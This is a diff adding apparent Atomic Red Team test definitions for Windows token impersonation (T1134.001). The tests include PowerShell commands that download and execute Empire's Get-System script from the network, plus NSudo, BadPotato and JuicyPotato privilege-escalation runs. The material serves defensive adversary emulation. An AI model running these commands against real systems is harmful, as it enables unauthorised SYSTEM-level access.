@@ -1,0 +1,109 @@
+technique_id: T1134.001
+name: 'Access Token Manipulation: Token Impersonation/Theft'
+platform: windows
+tests:
+- name: Named pipe client impersonation
+  description: 'Uses PowerShell and Empire''s [GetSystem module](https://github.com/BC-SECURITY/Empire/blob/v3.4.0/data/module_source/privesc/Get-System.ps1).
+    The script creates a named pipe, and a service that writes to that named pipe.
+    When the service connects to the named pipe, the script impersonates its security
+    context.
+
+    When executed successfully, the test displays the domain and name of the account
+    it''s impersonating (local SYSTEM).
+
+
+    Reference: https://blog.cobaltstrike.com/2014/04/02/what-happens-when-i-type-getsystem/'
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (IWR ''https://raw.githubusercontent.com/BC-SECURITY/Empire/f6efd5a963d424a1f983d884b637da868e5df466/data/module_source/privesc/Get-System.ps1''
+    -UseBasicParsing); Get-System -Technique NamedPipe -Verbose
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: '`SeDebugPrivilege` token duplication'
+  description: 'Uses PowerShell and Empire''s [GetSystem module](https://github.com/BC-SECURITY/Empire/blob/v3.4.0/data/module_source/privesc/Get-System.ps1).
+    The script uses `SeDebugPrivilege` to obtain, duplicate and impersonate the token
+    of a another process.
+
+    When executed successfully, the test displays the domain and name of the account
+    it''s impersonating (local SYSTEM).'
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (IWR ''https://raw.githubusercontent.com/BC-SECURITY/Empire/f6efd5a963d424a1f983d884b637da868e5df466/data/module_source/privesc/Get-System.ps1''
+    -UseBasicParsing); Get-System -Technique Token -Verbose
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Launch NSudo Executable
+  description: 'Launches the NSudo executable for a short period of time and then
+    exits.
+
+    NSudo download observed after maldoc execution. NSudo is a system management tool
+    for advanced users to launch programs with full privileges.'
+  command: 'Start-Process "#{nsudo_path}" -Argument "-U:T -P:E cmd"
+
+    Start-Sleep -Second 5
+
+    Stop-Process -Name "cmd" -force -erroraction silentlycontinue
+
+    '
+  cleanup: ''
+  input_arguments:
+    nsudo_path:
+      description: Path to the NSudoLG.exe file
+      type: path
+      default: PathToAtomicsFolder\T1134.001\bin\NSudoLG.exe
+- name: Bad Potato
+  description: 'https://github.com/BeichenDream/BadPotato
+
+    Privilege escalation using named pipe connections'
+  command: 'cd "PathToAtomicsFolder\..\ExternalPayloads"
+
+    Start-Process .\BadPotato.exe notepad.exe
+
+    Start-Sleep -Second 20
+
+    Stop-Process -Name "notepad" -force -erroraction silentlycontinue
+
+    Stop-Process -Name "BadPotato" -force -erroraction silentlycontinue
+
+    '
+  cleanup: 'taskkill /f /im notepad.exe
+
+    '
+  input_arguments: {}
+- name: Juicy Potato
+  description: "This native utilizes Juicy Potato to obtain privilege escalation.\
+    \ \nUpon successful execution of this test, a vulnerable CLSID will be used to\
+    \ execute a process with system permissions.\nThis tactic has been previously\
+    \ observed in SnapMC Ransomware, amongst numerous other campaigns. \n[Reference](https://blog.fox-it.com/2021/10/11/snapmc-skips-ransomware-steals-data/)"
+  command: 'cmd /c ''#{potato_path}'' -l ''#{listening_port}'' -t * -p ''#{target_exe}''
+    -c ''#{target_CLSID}''
+
+    '
+  cleanup: 'get-ciminstance Win32_Process | where-object { $_.Path -eq "#{target_exe}"
+    } | invoke-cimmethod -methodname "terminate" | out-null
+
+    get-ciminstance Win32_Process | where-object { $_.Path -eq "#{potato_path}" }
+    | invoke-cimmethod -methodname "terminate" | out-null
+
+    '
+  input_arguments:
+    potato_path:
+      description: Path to the JuicyPotato.exe file
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\JuicyPotato.exe
+    listening_port:
+      description: COM server listen port
+      type: integer
+      default: '7777'
+    target_exe:
+      description: Target executable to launch with system privileges
+      type: path
+      default: $env:windir\system32\notepad.exe
+    target_CLSID:
+      description: Vulnerable CLSID to impersonate privileges
+      type: string
+      default: '{F7FD3FD6-9994-452D-8DA7-9A8FD87AEEF4}'
